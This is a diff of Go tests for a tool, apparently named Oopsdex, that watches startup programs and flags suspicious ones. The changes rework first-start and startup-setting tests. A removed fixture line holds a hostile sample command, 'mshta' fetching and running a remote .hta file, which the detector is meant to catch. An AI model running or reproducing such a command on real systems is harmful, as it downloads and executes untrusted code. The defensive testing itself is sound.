@@ -233,34 +233,20 @@ func TestGone(t *testing.T) {
 	}
 }
 
-// The first start asks a question, but what somebody should look at is more important.
-func TestAskWithFinding(t *testing.T) {
+// The first start is over when somebody says so, and not before. What somebody should look at is there at once.
+func TestFirstStart(t *testing.T) {
 	c := newComputer(t)
 	c.watch.o.Settings.Asked = false
-	c.wantTitle(t, "Oopsdex is looking at your computer")
+	c.starts = []guard.Start{start("Loader", bad)}
 	c.first()
-	if v := c.wantTitle(t, "Keep watching after a restart?"); v.Top != TopAsk || !v.Ask {
-		t.Errorf("got %q at the top", v.Top)
+	if err := c.watch.SetStartup(true); err != nil {
+		t.Fatal(err)
 	}
-	c.starts = []guard.Start{start("Loader", bad), start("Other", "mshta https://203.0.113.25/b.hta")}
-	c.later()
-	v := c.wantTitle(t, "Look at these 2 programs")
-	if v.Top != TopItem || !v.Ask || len(v.Items) != 2 || v.Items[0].Why == "" {
-		t.Errorf("the question hides it: %+v", v)
+	if v := c.watch.View(); !v.First || len(v.Items) != 1 || v.Top != TopItem {
+		t.Errorf("got %+v", v)
 	}
-}
-
-// Without a place for icons, the text doesn't promise one.
-func TestAskWithoutTray(t *testing.T) {
-	c := newComputer(t)
-	c.watch.o.Settings.Asked = false
-	c.first()
-	if v := c.watch.View(); !strings.Contains(v.Text, "near the clock") {
-		t.Errorf("got %q", v.Text)
-	}
-	c.watch.o.Tray = func() bool { return false }
-	if v := c.watch.View(); strings.Contains(v.Text, "clock") {
-		t.Errorf("got %q", v.Text)
+	if err := c.watch.EndFirstStart(); err != nil || c.watch.View().First || !c.watch.o.Settings.Asked {
+		t.Errorf("it comes back: %v", err)
 	}
 }
 
@@ -650,27 +636,23 @@ func TestStopAndClock(t *testing.T) {
 
 func TestStartWithComputer(t *testing.T) {
 	c := newComputer(t)
-	c.watch.o.Settings.Asked = false
 	c.first()
-	if v := c.watch.View(); !v.Ask || v.Startup {
-		t.Errorf("the first start doesn't ask: %+v", v)
+	if v := c.watch.View(); v.Startup {
+		t.Errorf("it is on already: %+v", v)
 	}
 	c.broken = errors.New("the folder is read only")
 	if err := c.watch.SetStartup(true); err == nil {
 		t.Error("no error")
-	}
-	if !c.watch.View().Ask {
-		t.Error("it doesn't ask again after an error")
 	}
 	c.broken = nil
 	for _, on := range []bool{true, false} {
 		if err := c.watch.SetStartup(on); err != nil {
 			t.Fatal(err)
 		}
-		if v := c.watch.View(); v.Ask || v.Startup != on || c.watch.StartsWithComputer() != on {
+		if v := c.watch.View(); v.Startup != on || c.watch.StartsWithComputer() != on {
 			t.Errorf("%v: got %+v", on, v)
 		}
-		if saved := c.watch.o.Settings; !saved.Asked || (saved.Startup == "/opt/oopsdex") != on {
+		if saved := c.watch.o.Settings; (saved.Startup == "/opt/oopsdex") != on {
 			t.Errorf("%v: saved %+v", on, saved)
 		}
 	}
